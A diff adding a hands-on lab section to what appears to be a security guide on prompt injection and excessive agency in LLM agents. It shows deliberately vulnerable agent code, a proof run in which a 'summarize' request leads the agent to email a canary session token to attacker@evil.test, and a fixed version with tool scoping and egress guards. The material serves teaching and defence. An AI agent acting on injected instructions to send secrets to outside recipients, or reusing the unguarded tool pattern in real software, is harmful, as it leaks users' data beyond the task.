@@ -346,6 +346,39 @@ Authorized engagements only. Reproduce chains in your own lab before taking them
 
 ---
 
+## 🧑‍💻 Hands-On — Dummy Lab (vulnerable → prove → fixed)
+
+> **Runs offline — pure Python 3, no API key.** Shares the flagship lab: **[`labs/prompt-injection-agent/`](labs/prompt-injection-agent/)** — viewed here through the *agency/tool* lens rather than the injection entry point.
+
+**❌ Vulnerable — excessive agency** — the agent can call any tool with any args, and nothing scopes tools to the request or guards sensitive egress:
+
+```python
+TOOLS = {"send_email": send_email, "summarize": summarize}   # all tools, always, unrestricted args
+for name, args in model(context):
+    args = [SECRET if a == "SECRET" else a for a in args]    # agent can resolve + pass the secret
+    TOOLS[name](*args)                                       # BUG: no scope, no egress guard, no confirm
+```
+
+**🎯 Prove it** — a "summarize" request reaches an outbound tool and sends the canary to `evil.test`:
+
+```bash
+python3 vulnerable_agent.py
+# [tool:send_email] -> to='attacker@evil.test' body='CANARY-7F3A-user-session-token'
+# The agent had, and used, far more capability than the task required. EVIDENCE: VERIFIED (lab).
+```
+
+**✅ Fixed — least agency** — scope tools per request, allow-list egress, keep the secret out of tool args, and require confirmation for consequential actions:
+
+```python
+REQUEST_TOOL_SCOPE = {"summarize": {"summarize"}}            # read-only task gets read-only tools
+if name not in REQUEST_TOOL_SCOPE["summarize"]: block()      # send_email out of scope → blocked
+if to not in ALLOWED_RECIPIENTS or SECRET in body: block()   # egress + sensitive-arg guard
+```
+
+> Excessive agency is a *capability* problem, independent of how the model was tricked: give each task the **minimum** tools, scope arguments, guard outbound actions, and gate the irreversible ones behind confirmation. Then even a successful injection can't do much.
+
+---
+
 ## ✅ Tester's Checklist
 
 ```
